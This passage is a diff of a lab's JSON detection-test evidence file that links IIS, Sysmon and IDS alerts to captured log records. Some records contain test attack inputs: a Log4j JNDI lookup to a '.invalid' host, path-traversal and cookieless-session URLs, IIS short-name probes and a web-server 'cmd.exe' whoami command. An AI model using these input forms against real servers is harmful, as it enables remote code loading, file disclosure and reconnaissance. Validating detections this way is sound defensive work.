@@ -3,7 +3,7 @@
   "schemaVersion": 4,
   "classification": "evidence",
   "resultsDate": "2026-12-24",
-  "contentHash": "sha256-933601919c5c213a9bf1e134e7b4d7bb0598eef073c52c1721605013bfa9c831",
+  "contentHash": "sha256-2a92bf675578f5b216e095fa7a723818cb433ef7c4d5b95b79ebe0f28fbbde7d",
   "alertsSince": "2026-12-20T00:00:00Z",
   "alertsUntil": "2026-12-24T17:31:00Z",
   "coreTracedAt": "2026-12-24T14:15:00Z",
@@ -830,7 +830,9 @@
    "falsePositives": [
     "Applications that compile on first use and start a helper program"
    ],
-   "limitations": [],
+   "limitations": [
+    "The test page was compiled by its first visit. No vulnerability was used, and the command is fixed and harmless."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -841,8 +843,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-18 (same process tree)",
+   "evidenceId": "EV-32",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -872,7 +874,9 @@
    "falsePositives": [
     "Old applications that use cookieless sessions with relative links"
    ],
-   "limitations": [],
+   "limitations": [
+    "The rule finds the form of the request. No exploit was sent, and the server answered 404."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -883,8 +887,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-17 (web request seen by the IDS)",
+   "evidenceId": "EV-33",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -914,7 +918,9 @@
    "falsePositives": [
     "Scanners that test short file names, followed by a normal video or PDF download from the same address"
    ],
-   "limitations": [],
+   "limitations": [
+    "Both answers are normal server behaviour. The alert shows the traits of CVE-2026-145705, not an attack with it."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -925,8 +931,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-16 (web server log)",
+   "evidenceId": "EV-34",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -956,7 +962,9 @@
    "falsePositives": [
     "First request to a VB.NET page after an update or restart"
    ],
-   "limitations": [],
+   "limitations": [
+    "A web page in Visual Basic causes this alert the first time it is opened. Alone it proves nothing."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -967,8 +975,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-18 (processes of the web server)",
+   "evidenceId": "EV-35",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -998,7 +1006,9 @@
    "falsePositives": [
     "Vulnerability scanners that are run on purpose"
    ],
-   "limitations": [],
+   "limitations": [
+    "The rule finds the form of the request. No exploit was sent, and the server answered 404."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -1009,8 +1019,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-16 (web server log)",
+   "evidenceId": "EV-36",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -1041,7 +1051,9 @@
     "Management and backup servers",
     "Planned scans"
    ],
-   "limitations": [],
+   "limitations": [
+    "Three connections are the minimum of the rule. Only connections were opened, no logon and no file access."
+   ],
    "result": "PASS",
    "resultRun": "c20261224-054432",
    "resultNote": "",
@@ -1052,8 +1064,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-13 (connections recorded by Sysmon)",
+   "evidenceId": "EV-37",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -1127,7 +1139,9 @@
    "falsePositives": [
     "Vulnerability scanners that are run on purpose"
    ],
-   "limitations": [],
+   "limitations": [
+    "The address in the text ends in `.invalid` and cannot exist. The test page does not use Log4j."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -1138,8 +1152,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-17 (same request, seen by the IDS)",
+   "evidenceId": "EV-38",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -1169,7 +1183,9 @@
    "falsePositives": [
     "Vulnerability scanners that are run on purpose"
    ],
-   "limitations": [],
+   "limitations": [
+    "The test page ignores the value. The answer 200 is the normal page, not the file."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -1180,8 +1196,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-16 (web server log)",
+   "evidenceId": "EV-39",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -1212,7 +1228,9 @@
     "Planned scans",
     "A site with many broken links"
    ],
-   "limitations": [],
+   "limitations": [
+    "A slow scan stays below the limit. A broken web application can also cause many errors."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -1223,8 +1241,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-16 (web server log)",
+   "evidenceId": "EV-40",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -1255,7 +1273,9 @@
     "Planned updates of a website",
     "Editors and deployment tools"
    ],
-   "limitations": [],
+   "limitations": [
+    "Only Windows 11 records its web folder. The file here was the harmless page of the test itself."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -1266,8 +1286,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-19 (same file)",
+   "evidenceId": "EV-41",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -1307,7 +1327,9 @@
    "falsePositives": [
     "Monitoring pages that run system commands"
    ],
-   "limitations": [],
+   "limitations": [
+    "The rule joins the shell and the command. The command is fixed and harmless."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-082358",
    "resultNote": "",
@@ -1318,8 +1340,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-18 (same process tree)",
+   "evidenceId": "EV-42",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -1488,7 +1510,9 @@
     "Signatures that match normal administration traffic",
     "Vulnerability scanners that are run on purpose"
    ],
-   "limitations": [],
+   "limitations": [
+    "The message was one line of harmless text to the SSH port, which refused it. No attack took place and no command ran."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-110946",
    "resultNote": "",
@@ -1499,7 +1523,7 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
+   "evidenceId": "EV-43",
    "similarEvidence": null,
    "open": null
   },
@@ -1575,7 +1599,9 @@
     "Management, monitoring and backup servers",
     "Planned scans"
    ],
-   "limitations": [],
+   "limitations": [
+    "Normal administration that reaches four machines in a short time causes the same alert."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-110946",
    "resultNote": "",
@@ -1586,7 +1612,7 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
+   "evidenceId": "EV-44",
    "similarEvidence": null,
    "open": null
   },
@@ -1662,7 +1688,9 @@
    "falsePositives": [
     "Planned scans that were not registered"
    ],
-   "limitations": [],
+   "limitations": [
+    "All six texts were in one harmless line, sent on purpose. Real activity would be spread over time."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-110946",
    "resultNote": "",
@@ -1673,7 +1701,7 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
+   "evidenceId": "EV-45",
    "similarEvidence": null,
    "open": null
   },
@@ -1749,7 +1777,9 @@
     "Planned scans",
     "Signatures that match normal use of a database or remote desktop"
    ],
-   "limitations": [],
+   "limitations": [
+    "The source is the alias of every unregistered machine. That it was Kali rests on the report of Kali itself (case)."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-170056",
    "resultNote": "",
@@ -1760,8 +1790,8 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
-   "similarEvidence": "EV-14, EV-15 (same scan)",
+   "evidenceId": "EV-46",
+   "similarEvidence": null,
    "open": null
   },
   {
@@ -1792,7 +1822,9 @@
     "Very old Windows systems, printers and storage devices",
     "Planned scans"
    ],
-   "limitations": [],
+   "limitations": [
+    "Finds the greeting only. No exploit was sent, and nothing shows whether the target accepts version 1."
+   ],
    "result": "PASS",
    "resultRun": "t20261224-110946",
    "resultNote": "",
@@ -1803,7 +1835,7 @@
    "attributionBasis": "reports",
    "currentVersion": null,
    "testRan": true,
-   "evidenceId": null,
+   "evidenceId": "EV-47",
    "similarEvidence": null,
    "open": null
   },
@@ -4419,8 +4451,8 @@
    "tracedIn": [
     "c20261224-054432"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-37",
+   "status": "open"
   },
   {
    "id": "A-123",
@@ -4795,8 +4827,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-38",
+   "status": "open"
   },
   {
    "id": "A-141",
@@ -4816,8 +4848,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-39",
+   "status": "open"
   },
   {
    "id": "A-142",
@@ -4837,8 +4869,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-42",
+   "status": "open"
   },
   {
    "id": "A-143",
@@ -4900,8 +4932,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-41",
+   "status": "open"
   },
   {
    "id": "A-146",
@@ -4963,8 +4995,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-40",
+   "status": "open"
   },
   {
    "id": "A-149",
@@ -4984,8 +5016,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-33",
+   "status": "open"
   },
   {
    "id": "A-150",
@@ -5005,8 +5037,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-34",
+   "status": "open"
   },
   {
    "id": "A-151",
@@ -5068,8 +5100,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-35",
+   "status": "open"
   },
   {
    "id": "A-154",
@@ -5171,8 +5203,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-36",
+   "status": "open"
   },
   {
    "id": "A-159",
@@ -5192,8 +5224,8 @@
    "tracedIn": [
     "t20261224-082358"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-32",
+   "status": "open"
   },
   {
    "id": "A-160",
@@ -5213,8 +5245,8 @@
    "tracedIn": [
     "t20261224-110946"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-43",
+   "status": "open"
   },
   {
    "id": "A-161",
@@ -5339,8 +5371,8 @@
    "tracedIn": [
     "t20261224-110946"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-47",
+   "status": "open"
   },
   {
    "id": "A-167",
@@ -5360,8 +5392,8 @@
    "tracedIn": [
     "t20261224-110946"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-45",
+   "status": "open"
   },
   {
    "id": "A-168",
@@ -5381,8 +5413,8 @@
    "tracedIn": [
     "t20261224-110946"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-44",
+   "status": "open"
   },
   {
    "id": "A-169",
@@ -7655,8 +7687,8 @@
    "tracedIn": [
     "t20261224-170056"
    ],
-   "evidenceId": null,
-   "status": null
+   "evidenceId": "EV-46",
+   "status": "open"
   },
   {
    "id": "A-284",
@@ -9332,7 +9364,7 @@
    "fields": {
     "rule.name": "Lab IDS Unlisted machine contacts a management port",
     "source.ip": "203.0.113.254",
-    "source.port": "63,420",
+    "source.port": "63420",
     "destination.ip": "192.0.2.14",
     "destination.port": "22",
     "network.transport": "tcp"
@@ -9372,6 +9404,1146 @@
     "source.ip": "203.0.113.254",
     "destination.ip": "192.0.2.14",
     "destination.port": "73"
+   }
+  },
+  {
+   "id": "EV-32-01",
+   "basis": "captured",
+   "category": "sysmon",
+   "timestamp": "2026-12-24T08:26:23.699Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "iis_compile_then_child",
+   "alertId": "A-159",
+   "evidenceId": "EV-32",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "event.code": "1",
+    "user.name": "detection-test",
+    "process.parent.name": "w3wp.exe",
+    "process.name": "vbc.exe",
+    "process.command_line": "\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\vbc.exe\" /noconfig @\"C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\Temporary ASP.NET Files\\root\\7ca3a908\\75a9686\\d02ga41k.cmdline\""
+   }
+  },
+  {
+   "id": "EV-32-02",
+   "basis": "captured",
+   "category": "sysmon",
+   "timestamp": "2026-12-24T08:26:48.520Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "iis_compile_then_child",
+   "alertId": "A-159",
+   "evidenceId": "EV-32",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "event.code": "1",
+    "user.name": "detection-test",
+    "process.parent.name": "w3wp.exe",
+    "process.name": "cmd.exe",
+    "process.command_line": "\"cmd.exe\" /c echo detection-test & whoami & hostname"
+   }
+  },
+  {
+   "id": "EV-33-01",
+   "basis": "captured",
+   "category": "network",
+   "timestamp": "2026-12-24T08:26:48.809Z",
+   "endpointId": null,
+   "count": 1,
+   "ruleId": "iis_cookieless_traversal",
+   "alertId": "A-149",
+   "evidenceId": "EV-33",
+   "fields": {
+    "event.dataset": "suricata.eve",
+    "source.ip": "192.0.2.10",
+    "destination.ip": "192.0.2.12",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.original": "/(X(DETECTIONTEST))/WebResource.axd"
+   }
+  },
+  {
+   "id": "EV-34-01",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "iis_short_name_then_partial",
+   "alertId": "A-150",
+   "evidenceId": "EV-34",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/DETECT~1.TXT"
+   }
+  },
+  {
+   "id": "EV-34-02",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "iis_short_name_then_partial",
+   "alertId": "A-150",
+   "evidenceId": "EV-34",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "206",
+    "url.path": "/sample.txt"
+   }
+  },
+  {
+   "id": "EV-35-01",
+   "basis": "captured",
+   "category": "sysmon",
+   "timestamp": "2026-12-24T08:26:23.699Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "iis_vb_compilation",
+   "alertId": "A-153",
+   "evidenceId": "EV-35",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "event.code": "1",
+    "user.name": "detection-test",
+    "process.parent.name": "w3wp.exe",
+    "process.name": "vbc.exe"
+   }
+  },
+  {
+   "id": "EV-36-01",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "nemesiis_request",
+   "alertId": "A-158",
+   "evidenceId": "EV-36",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/.../.../aspnet_webadmin/detection-test"
+   }
+  },
+  {
+   "id": "EV-37-01",
+   "basis": "captured",
+   "category": "sysmon",
+   "timestamp": "2026-12-24T08:06:56.360Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "smb_many_targets",
+   "alertId": "A-122",
+   "evidenceId": "EV-37",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "event.code": "3",
+    "process.name": "powershell.exe",
+    "source.ip": "192.0.2.12",
+    "destination.ip": "192.0.2.11",
+    "destination.port": "445"
+   }
+  },
+  {
+   "id": "EV-37-02",
+   "basis": "captured",
+   "category": "sysmon",
+   "timestamp": "2026-12-24T08:06:56.368Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "smb_many_targets",
+   "alertId": "A-122",
+   "evidenceId": "EV-37",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "event.code": "3",
+    "process.name": "powershell.exe",
+    "source.ip": "192.0.2.12",
+    "destination.ip": "192.0.2.13",
+    "destination.port": "445"
+   }
+  },
+  {
+   "id": "EV-37-03",
+   "basis": "captured",
+   "category": "sysmon",
+   "timestamp": "2026-12-24T08:06:56.369Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "smb_many_targets",
+   "alertId": "A-122",
+   "evidenceId": "EV-37",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "event.code": "3",
+    "process.name": "powershell.exe",
+    "source.ip": "192.0.2.12",
+    "destination.ip": "192.0.2.14",
+    "destination.port": "445"
+   }
+  },
+  {
+   "id": "EV-38-01",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_expression_injection",
+   "alertId": "A-140",
+   "evidenceId": "EV-38",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "200",
+    "url.path": "/default.aspx",
+    "url.query": "q=${jndi:ldap://example.invalid/detection-test}"
+   }
+  },
+  {
+   "id": "EV-39-01",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_path_traversal",
+   "alertId": "A-141",
+   "evidenceId": "EV-39",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "200",
+    "url.path": "/default.aspx",
+    "url.query": "file=../../detection-test.txt"
+   }
+  },
+  {
+   "id": "EV-40-01",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/.../.../aspnet_webadmin/detection-test"
+   }
+  },
+  {
+   "id": "EV-40-02",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/WebResource.axd"
+   }
+  },
+  {
+   "id": "EV-40-03",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/DETECT~1.TXT"
+   }
+  },
+  {
+   "id": "EV-40-04",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/nice+ports,/Trinity.txt.bak"
+   }
+  },
+  {
+   "id": "EV-40-05",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-0.html"
+   }
+  },
+  {
+   "id": "EV-40-06",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-1.html"
+   }
+  },
+  {
+   "id": "EV-40-07",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-2.html"
+   }
+  },
+  {
+   "id": "EV-40-08",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-3.html"
+   }
+  },
+  {
+   "id": "EV-40-09",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-4.html"
+   }
+  },
+  {
+   "id": "EV-40-10",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-5.html"
+   }
+  },
+  {
+   "id": "EV-40-11",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-6.html"
+   }
+  },
+  {
+   "id": "EV-40-12",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-7.html"
+   }
+  },
+  {
+   "id": "EV-40-13",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-8.html"
+   }
+  },
+  {
+   "id": "EV-40-14",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-9.html"
+   }
+  },
+  {
+   "id": "EV-40-15",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-10.html"
+   }
+  },
+  {
+   "id": "EV-40-16",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-11.html"
+   }
+  },
+  {
+   "id": "EV-40-17",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-12.html"
+   }
+  },
+  {
+   "id": "EV-40-18",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-13.html"
+   }
+  },
+  {
+   "id": "EV-40-19",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-14.html"
+   }
+  },
+  {
+   "id": "EV-40-20",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-15.html"
+   }
+  },
+  {
+   "id": "EV-40-21",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
+    "source.ip": "192.0.2.10",
+    "http.request.method": "GET",
+    "http.response.status_code": "404",
+    "url.path": "/detection-test/unknown-16.html"
+   }
+  },
+  {
+   "id": "EV-40-22",
+   "basis": "captured",
+   "category": "iis",
+   "timestamp": "2026-12-24T08:26:48.000Z",
+   "endpointId": "ENDPOINT-02",
+   "count": 1,
+   "ruleId": "web_reconnaissance",
+   "alertId": "A-148",
+   "evidenceId": "EV-40",
+   "fields": {
+    "host.name": "ENDPOINT-02",
